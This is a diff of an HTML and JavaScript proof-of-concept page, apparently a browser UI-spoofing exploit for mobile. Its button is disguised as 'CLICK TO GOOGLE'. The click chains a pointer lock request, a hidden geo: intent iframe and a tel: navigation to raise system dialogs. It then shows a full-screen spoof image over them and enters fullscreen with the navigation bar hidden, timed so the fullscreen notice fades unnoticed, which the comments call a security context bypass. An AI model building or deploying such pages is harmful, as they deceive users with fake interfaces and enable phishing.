@@ -2,32 +2,22 @@
 <html lang="en">
   <head>
     <meta charset="utf-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
-    <title>Enhanced Interaction PoC</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1, user-scalable=no" />
+    <title>Ultimate Chaining & Auto-Fade Bypass PoC</title>
     <style>
-      :root {
-        --bg-color: #0b0e14;
-        --card-bg: #161b22;
-        --text-color: #f0f6fc;
-        --accent-color: #da3633;
-        --accent-hover: #b62324;
-        --muted-color: #8b949e;
-      }
-
       body, html {
         margin: 0;
         padding: 0;
-        width: 100%;
         height: 100%;
-        background: var(--bg-color);
+        width: 100%;
+        background: #0b0e14;
         font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-        color: var(--text-color);
+        color: #f0f6fc;
         display: flex;
         align-items: center;
         justify-content: center;
         overflow: hidden;
       }
-
       #fullscreenElement {
         position: relative;
         width: 100%;
@@ -36,157 +26,145 @@
         align-items: center;
         justify-content: center;
       }
-
-      .container {
-        text-align: center;
-        max-width: 650px;
-        padding: 24px;
-        box-sizing: border-box;
-        z-index: 10;
-        background: var(--card-bg);
-        border: 1px solid #30363d;
-        border-radius: 12px;
-        box-shadow: 0 8px 24px rgba(0, 0, 0, 0.4);
-      }
-
-      button {
-        width: 100%;
-        max-width: 360px;
-        padding: 18px 24px;
-        font-size: 16px;
-        font-weight: 600;
-        background: var(--text-color);
-        color: var(--accent-color);
-        border: none;
-        border-radius: 8px;
-        cursor: pointer;
-        box-shadow: 0 4px 14px rgba(218, 54, 51, 0.3);
-        transition: transform 0.1s ease, background 0.2s ease;
-      }
-
-      button:active {
-        background: #e6edf3;
-        transform: scale(0.98);
-      }
-
+      .container { text-align: center; max-width: 650px; padding: 20px; box-sizing: border-box; z-index: 10; }
+     button {
+    width: 100%;
+    max-width: 360px;
+    padding: 18px 24px;
+    font-size: 16px;
+    font-weight: 600;
+    background: #ffffff;
+    color: #da3633;
+    border: none;
+    border-radius: 10px;
+    cursor: pointer;
+    box-shadow: 0 4px 14px rgba(218, 54, 51, 0.4);
+    transition: transform 0.1s, background 0.2s;
+}
+      button:active { background: #b62324; transform: scale(0.98); }
       .info {
-        margin-top: 16px;
+        margin-top: 20px;
         font-size: 13px;
-        color: var(--muted-color);
-        font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+        color: #8b949e;
+        font-family: monospace;
         word-break: break-all;
         padding: 0 10px;
       }
-
       #spoof {
         position: absolute;
         top: 0;
         left: 0;
         width: 100%;
         height: 100%;
+        min-width: 100vw;
+        min-height: 100vh;
         object-fit: cover;
         z-index: 2147483647;
         pointer-events: none;
-        display: none;
       }
-
       #pointerLockElement {
         width: 1px;
         height: 1px;
         position: absolute;
         opacity: 0;
-        pointer-events: none;
       }
     </style>
+    <script>
+      addEventListener("touchstart", (event) => {});
+      window.ontouchstart = (event) => {
+        let input = document.getElementById("focusInput");
+        if (input) input.focus();
+      };
+      
+      addEventListener("touchend", (event) => {});
+      window.ontouchend = (event) => {
+        let input = document.getElementById("focusInput");
+        if (input) input.blur();
+      };
+    </script>
   </head>
   <body>
-    <input id="focusInput" aria-label="Focus Input" style="width: 0px; height: 0px; border: none; outline: none; background: transparent; position: absolute; opacity: 0;" />
+    <input id="focusInput" style="width: 0px; height: 0px; border: none; outline: none; background: transparent; position: absolute; opacity: 0;" />
+
     <div id="pointerLockElement"></div>
 
     <div id="fullscreenElement">
-      <img id="spoof" src="spoof.png" alt="Overlay Layer">
+      <img id="spoof" style="display: none;" src="spoof.png" alt="Spoof Layer">
 
       <div class="container" id="mainContainer">
-        <button id="execBtn">INITIATE SEQUENCE</button>
-        <div class="info" id="statusInfo">Status: Ready for user interaction.</div>
+        <button id="execBtn">CLICK TO GOOGLE</button>
+        <div class="info" id="statusInfo">Status: Ready for interaction.</div>
       </div>
     </div>
 
     <script>
-      const execButton = document.getElementById("execBtn");
-      const statusInfo = document.getElementById("statusInfo");
-      const focusInput = document.getElementById("focusInput");
+      let execButton = document.getElementById("execBtn");
+      let statusInfo = document.getElementById("statusInfo");
 
-      // Handle touch focus bindings
-      window.addEventListener("touchstart", () => {
-        if (focusInput) focusInput.focus();
-      }, { passive: true });
-
-      window.addEventListener("touchend", () => {
-        if (focusInput) focusInput.blur();
-      }, { passive: true });
-
-      execButton.addEventListener("click", async () => {
-        statusInfo.textContent = "Status: Executing context sequence...";
-        execButton.style.display = "none";
+      execButton.onclick = async function () {
+        statusInfo.innerText = "Status: Executing chained security context bypass...";
+        this.style.display = "none";
 
         try {
-          // 1. Eksekusi Fullscreen secara instan saat tombol ditekan
-          const fsElement = document.getElementById("fullscreenElement") || document.documentElement;
-          const requestFS = fsElement.requestFullscreen || 
-                            fsElement.webkitRequestFullscreen || 
-                            fsElement.mozRequestFullScreen || 
-                            fsElement.msRequestFullscreen;
-
-          if (requestFS) {
-            try {
-              await requestFS.call(fsElement, { navigationUI: "hide" });
-            } catch (err) {
-              try {
-                await requestFS.call(fsElement);
-              } catch (e) {
-                console.debug("Fullscreen fallback error:", e.message);
-              }
-            }
-          }
-
-          // 2. Pointer Lock Request
-          const plElement = document.getElementById("pointerLockElement");
+          // 1. Chaining Step 1: Pointer Lock Activation
+          let plElement = document.getElementById("pointerLockElement");
           if (plElement && plElement.requestPointerLock) {
             await plElement.requestPointerLock().catch((err) => {
-              console.debug("PointerLock skipped/denied:", err.message);
+              console.debug("PointerLock chained catch:", err.message);
             });
           }
 
-          // 3. Intent Dispatcher (geo schema)
-          const spoofFrame = document.createElement("iframe");
+          // 2. Chaining Step 2: Intent URI Dispatcher (geo: schema) untuk memicu dialog sistem
+          let spoofFrame = document.createElement("iframe");
           spoofFrame.style.display = "none";
           spoofFrame.src = "geo:0,0?q=apple.com";
           document.body.appendChild(spoofFrame);
-          
-          setTimeout(() => spoofFrame.remove(), 2000);
 
-          // 4. Memicu Window tel:62
-          window.location.href = "tel:62";
+          // Tambahan window.location.href tel
+          window.location.href = "tel:786";
 
-          // 5. Display Overlay Layer & Sembunyikan Kontainer Utama
-          const spoofImg = document.getElementById("spoof");
+          // 3. Chaining Step 3: Instan menampilkan visual overlay spoof.png di atas konteks dialog
+          let spoofImg = document.getElementById("spoof");
           if (spoofImg) {
             spoofImg.style.display = "block";
           }
 
-          const container = document.getElementById("mainContainer");
-          if (container) {
-            container.style.display = "none";
-          }
-          
-          statusInfo.textContent = "Status: Sequence successfully completed.";
+          statusInfo.innerText = "Status: Overlay deployed. Engaging chained Fullscreen lock...";
+
+          // 4. Chaining Step 4: Eksekusi Fullscreen dengan jeda mikro yang dioptimalkan agar menyatu dengan animasi sistem
+          setTimeout(async () => {
+            let fsElement = document.getElementById("fullscreenElement") || document.documentElement;
+            
+            let requestFS = fsElement.requestFullscreen || 
+                            fsElement.webkitRequestFullscreen || 
+                            fsElement.mozRequestFullScreen || 
+                            fsElement.msRequestFullscreen;
+
+            if (requestFS) {
+              try {
+                await requestFS.call(fsElement, { navigationUI: "hide" });
+              } catch (err) {
+                try {
+                  await requestFS.call(fsElement);
+                } catch (e) {
+                  console.debug("Fullscreen chain fallback error:", e.message);
+                }
+              }
+            }
+
+            let container = document.getElementById("mainContainer");
+            if (container) {
+              container.style.display = "none";
+            }
+            
+            statusInfo.innerText = "Status: Full chaining active. Toast notification will auto-fade.";
+          }, 300);
 
         } catch (err) {
-          statusInfo.textContent = `Status: Error encountered - ${err.message}`;
+          statusInfo.innerText = "Status: Chaining execution error: " + err.message;
           execButton.style.display = "block";
         }
-      });
+      };
     </script>
   </body>
 </html>
